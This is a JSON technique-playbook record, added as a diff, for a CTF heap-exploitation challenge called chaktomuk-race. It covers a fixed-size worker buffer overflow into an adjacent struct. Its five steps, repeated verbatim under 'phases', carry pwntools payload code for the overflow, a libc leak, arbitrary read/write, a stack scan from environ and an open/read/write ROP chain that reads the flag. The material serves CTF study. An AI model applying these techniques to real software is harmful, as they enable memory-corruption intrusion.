@@ -1,0 +1,397 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [
+    {
+      "kind": "decompiled_function",
+      "description": "Worker copy with fixed 0x100 destination and attacker-controlled length",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "heap_observation",
+      "description": "Adjacent struct overwritten by the survey overflow and original data pointer retained",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "libc_leak",
+      "description": "Unsorted-bin fd/bk and page-aligned base verified with ELF magic",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "stack_leak",
+      "description": "environ pointer and main saved-return address found on the stack",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "service_output",
+      "description": "Flag read from the target's file by the ORW chain",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 30,
+    "max_minutes": 120,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "pwn-fixed-survey-buffer-overflow-adjacent-struct-takeover",
+  "technique_id": "TECH-184DC8B961D5CDD8",
+  "name": "Fixed-size background survey buffer overflow into adjacent channel struct for arbitrary read/write and stack ORW ROP",
+  "category": "pwn",
+  "schema_category": "",
+  "subcategory": "heap_overflow",
+  "platform": "glibc menu-driven channel/survey challenge (AICA chaktomuk-race)",
+  "difficulty": "hard",
+  "os": "Linux",
+  "services": [],
+  "technologies": [
+    "glibc heap",
+    "pthread worker",
+    "seccomp BPF"
+  ],
+  "description": "A menu command accepts a water/note length up to the channel capacity (0x1000) but the background survey worker copies that many bytes into a fixed 0x100 survey buffer allocated immediately after the adjacent channel struct. Surveying a channel with more than 0x100 bytes overwrites the next channel's chunk header and {id, water, capacity, data, survey, length, hash} fields. Setting only the victim's water keeps its original data pointer and turns draw into a heap/stack leak; setting data + capacity + water turns draw/pour into arbitrary read/write. A freed large data chunk supplies the unsorted-bin libc anchor. After resolving environ, scan the stack for main's saved return address (libc_base+0x27781 in the tested build) and overwrite it with a seccomp-safe open/read/write ROP chain.",
+  "concept": "Attacker-controlled worker copy length vs fixed output buffer; the next allocation is a menu object with useful pointer/size fields.",
+  "objective": "Turn a fixed-size worker output buffer overflow into adjacent menu-object takeover, then arbitrary read/write, libc/stack leaks, and a seccomp-safe ORW chain on main's saved return address.",
+  "prerequisites": [],
+  "indicators": [
+    "worker loop: for (i=0; i<obj->len; i++) obj->out[i] = obj->data[i]; with obj->out = malloc(0x100)",
+    "obj->len can be set up to a 0x1000 capacity, or to an arbitrary value after corrupting the adjacent object",
+    "largest capacity allocation >0x410 can be freed into the unsorted bin",
+    "draw command writes obj->len bytes from obj->data_ptr without re-checking capacity"
+  ],
+  "flag_method": {
+    "method": "ROP open/read/write over /flag, /flag.txt, /app/flag; output matches AICA{...}",
+    "location": "target filesystem",
+    "format": "AICA{...}"
+  },
+  "lessons_learned": [
+    "A fixed-size background worker output buffer is a heap overflow even when the menu command itself is bounds-checked against a larger capacity.",
+    "The allocation order struct/data/out makes the next channel struct the natural overflow victim; overwriting only water preserves its data pointer for a leak.",
+    "The same downstream workflow as the aliased saved-size playbook applies: unsorted-bin libc anchor, environ stack leak, main-return scan, seccomp-safe ORW.",
+    "Keep the chain short enough to stay inside the stack mapping above environ; the 3-path + 0x200 buffer chain fits, a 6-path + 0x200 chain does not.",
+    "Reuse same-platform libc offsets only after verifying the ELF magic at the candidate base."
+  ],
+  "negative_results": [],
+  "source": {},
+  "source_urls": [],
+  "source_repository": "",
+  "author": "",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Reproduced end-to-end against the authorized AICA chaktomuk-race remote service; service output contained the flag.",
+    "evidence": "reports/writeups/chaktomuk-race.md and reports/writeups/chaktomuk-race-exploit.py",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-05T08:14:03.546107+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Reproduced end-to-end against the authorized AICA chaktomuk-race remote service; service output contained the flag. reports/writeups/chaktomuk-race.md and reports/writeups/chaktomuk-race-exploit.py",
+  "when": {
+    "signals": [
+      "menu-driven binary with a background worker/thread and a survey/measure/report command",
+      "a length field is validated against a large capacity but a fixed 0x100 output buffer is used for the copy",
+      "channel/note object fields include {id, length, capacity, data_ptr, out_ptr, out_len}",
+      "seccomp installed at startup; open/read/write allowed but execve denied"
+    ],
+    "services": [],
+    "os": "Linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "map-objects-and-worker",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Map the channel struct and the worker copy",
+      "action": "Decompile the menu handlers and the worker. Identify the struct layout and the survey copy. In the tested binary: struct {id@0, water@8, capacity@0x10, resolution@0x18, data@0x20, survey@0x28, survey_len@0x30, hash@0x38}; dig allocates calloc(0x40), malloc(capacity), malloc(0x100); the worker copies water bytes from data to survey.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "r2",
+        "ghidra"
+      ],
+      "command": "r2 -A -q -c 'afl; pdf @ main; pd 220 @ 0x1cc0' ./chal",
+      "commands": [],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The worker copy length is channel->water, the destination is a fixed 0x100 heap chunk, and the next heap chunk is the following channel's struct.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use gdb with breakpoints on malloc/free and inspect the heap after each menu command.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "heap-layout-and-water-only-overflow",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Overflow only the adjacent object's water field",
+      "action": "Allocate A (capacity 0x200), B (0x1000), C (0x500). Pour A with 0x120 bytes: 0x100 padding, then a valid next-chunk header (prev_size=0, size=0x51), then B.id and B.water=large. Stop before B.data so B keeps its real data pointer. Survey A and settle.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "pwntools"
+      ],
+      "command": "",
+      "commands": [],
+      "code": "payload = b'A'*0x100 + p64(0) + p64(0x51) + p64(2) + p64(0x1300)\npour(1, payload); survey(1, 1); settle()",
+      "language": "python",
+      "tool": "",
+      "expected": "No crash; B.water is now 0x1300 while B.data still points at B's original data chunk.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Adjust the header size to the victim chunk's real size (inspect via pwn_heap_replay).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "medium"
+    },
+    {
+      "id": "unsorted-libc-leak",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Free a large data chunk and leak libc through draw",
+      "action": "Abandon C so its >0x410 data chunk lands in the unsorted bin. Draw B with B.water large enough to reach the freed C data; its first qwords are fd/bk = main_arena+0x60. In the tested build the leak was at draw offset 0x1170 and libc_base = leak - 0x219ac8.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "pwntools"
+      ],
+      "command": "",
+      "commands": [],
+      "code": "abandon(3)\ndata = draw(2, 0x1300)\nleak = u64(data[0x1170:0x1178])\nbase = leak - 0x219ac8",
+      "language": "python",
+      "tool": "",
+      "expected": "fd == bk; base is page aligned and starts with \\x7fELF when read.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the leak offset changes, dump the heap and locate the unsorted fd/bk pair; verify base with an ELF-magic read.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "arbitrary-read-write-setter",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Overwrite data/capacity/water for arbitrary read/write",
+      "action": "Pour a 0x150-byte payload into A to overwrite B's header plus all fields through hash: id=2, water=n, capacity=n or larger, data=target. Then draw B n reads target; pour B writes n bytes to target.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "pwntools"
+      ],
+      "command": "",
+      "commands": [],
+      "code": "pl = b'C'*0x100 + p64(0)+p64(0x51)+p64(2)+p64(n)+p64(n)+p64(0)+p64(target)+p64(0)+p64(0)+p64(0)\npour(1, pl); survey(1,0); settle()\nread = draw(2, n)          # arbitrary read\n# pour(2, data)            # arbitrary write",
+      "language": "python",
+      "tool": "",
+      "expected": "Read/write works against heap and stack addresses; keep the victim's chunk size valid.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If pour crashes on long writes, reduce the blob length or place the chain data below the saved return slot.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "medium"
+    },
+    {
+      "id": "stack-and-orw",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "environ, main return, seccomp-safe ORW",
+      "action": "Read environ = base+0x220de8. Read 0x6000 bytes below environ; find p64(base+0x27781) (saved return after main, at environ-0x140 in the tested build). Build the ORW chain with libc gadgets and write it at that slot with pour B. Trigger leave (menu 10).",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "pwntools"
+      ],
+      "command": "",
+      "commands": [],
+      "code": "env = u64(arb_read(base+0x220de8, 8))\ndump = arb_read(env-0x6000, 0x6000)\nR = env-0x6000 + dump.find(p64(base+0x27781))\nblob = build_chain(base, R, ['/flag','/flag.txt','/app/flag'])\nsetb(R, len(blob), len(blob)); pour(2, blob)\nleave()",
+      "language": "python",
+      "tool": "",
+      "expected": "The chain opens a flag path, reads and writes it to stdout, then exits.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the chain is too long for the stack above environ, use fewer paths or a smaller buffer; or pivot to a lower stack address.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "medium"
+    }
+  ],
+  "phases": [
+    {
+      "id": "map-objects-and-worker",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Map the channel struct and the worker copy",
+      "action": "Decompile the menu handlers and the worker. Identify the struct layout and the survey copy. In the tested binary: struct {id@0, water@8, capacity@0x10, resolution@0x18, data@0x20, survey@0x28, survey_len@0x30, hash@0x38}; dig allocates calloc(0x40), malloc(capacity), malloc(0x100); the worker copies water bytes from data to survey.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "r2",
+        "ghidra"
+      ],
+      "command": "r2 -A -q -c 'afl; pdf @ main; pd 220 @ 0x1cc0' ./chal",
+      "commands": [],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The worker copy length is channel->water, the destination is a fixed 0x100 heap chunk, and the next heap chunk is the following channel's struct.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use gdb with breakpoints on malloc/free and inspect the heap after each menu command.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "heap-layout-and-water-only-overflow",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Overflow only the adjacent object's water field",
+      "action": "Allocate A (capacity 0x200), B (0x1000), C (0x500). Pour A with 0x120 bytes: 0x100 padding, then a valid next-chunk header (prev_size=0, size=0x51), then B.id and B.water=large. Stop before B.data so B keeps its real data pointer. Survey A and settle.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "pwntools"
+      ],
+      "command": "",
+      "commands": [],
+      "code": "payload = b'A'*0x100 + p64(0) + p64(0x51) + p64(2) + p64(0x1300)\npour(1, payload); survey(1, 1); settle()",
+      "language": "python",
+      "tool": "",
+      "expected": "No crash; B.water is now 0x1300 while B.data still points at B's original data chunk.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Adjust the header size to the victim chunk's real size (inspect via pwn_heap_replay).",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "medium"
+    },
+    {
+      "id": "unsorted-libc-leak",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Free a large data chunk and leak libc through draw",
+      "action": "Abandon C so its >0x410 data chunk lands in the unsorted bin. Draw B with B.water large enough to reach the freed C data; its first qwords are fd/bk = main_arena+0x60. In the tested build the leak was at draw offset 0x1170 and libc_base = leak - 0x219ac8.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "pwntools"
+      ],
+      "command": "",
+      "commands": [],
+      "code": "abandon(3)\ndata = draw(2, 0x1300)\nleak = u64(data[0x1170:0x1178])\nbase = leak - 0x219ac8",
+      "language": "python",
+      "tool": "",
+      "expected": "fd == bk; base is page aligned and starts with \\x7fELF when read.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the leak offset changes, dump the heap and locate the unsorted fd/bk pair; verify base with an ELF-magic read.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "arbitrary-read-write-setter",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Overwrite data/capacity/water for arbitrary read/write",
+      "action": "Pour a 0x150-byte payload into A to overwrite B's header plus all fields through hash: id=2, water=n, capacity=n or larger, data=target. Then draw B n reads target; pour B writes n bytes to target.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "pwntools"
+      ],
+      "command": "",
+      "commands": [],
+      "code": "pl = b'C'*0x100 + p64(0)+p64(0x51)+p64(2)+p64(n)+p64(n)+p64(0)+p64(target)+p64(0)+p64(0)+p64(0)\npour(1, pl); survey(1,0); settle()\nread = draw(2, n)          # arbitrary read\n# pour(2, data)            # arbitrary write",
+      "language": "python",
+      "tool": "",
+      "expected": "Read/write works against heap and stack addresses; keep the victim's chunk size valid.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If pour crashes on long writes, reduce the blob length or place the chain data below the saved return slot.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "medium"
+    },
+    {
+      "id": "stack-and-orw",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "environ, main return, seccomp-safe ORW",
+      "action": "Read environ = base+0x220de8. Read 0x6000 bytes below environ; find p64(base+0x27781) (saved return after main, at environ-0x140 in the tested build). Build the ORW chain with libc gadgets and write it at that slot with pour B. Trigger leave (menu 10).",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "pwntools"
+      ],
+      "command": "",
+      "commands": [],
+      "code": "env = u64(arb_read(base+0x220de8, 8))\ndump = arb_read(env-0x6000, 0x6000)\nR = env-0x6000 + dump.find(p64(base+0x27781))\nblob = build_chain(base, R, ['/flag','/flag.txt','/app/flag'])\nsetb(R, len(blob), len(blob)); pour(2, blob)\nleave()",
+      "language": "python",
+      "tool": "",
+      "expected": "The chain opens a flag path, reads and writes it to stdout, then exits.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the chain is too long for the stack above environ, use fewer paths or a smaller buffer; or pivot to a lower stack address.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "medium"
+    }
+  ],
+  "tools": [
+    "r2/ghidra",
+    "pwntools",
+    "gdb",
+    "seccomp-tools"
+  ],
+  "playbook_type": "technique",
+  "success_count": 1,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-05T08:14:03.546635+00:00",
+  "updated_at": "2026-12-05T08:14:03.572102+00:00"
+}
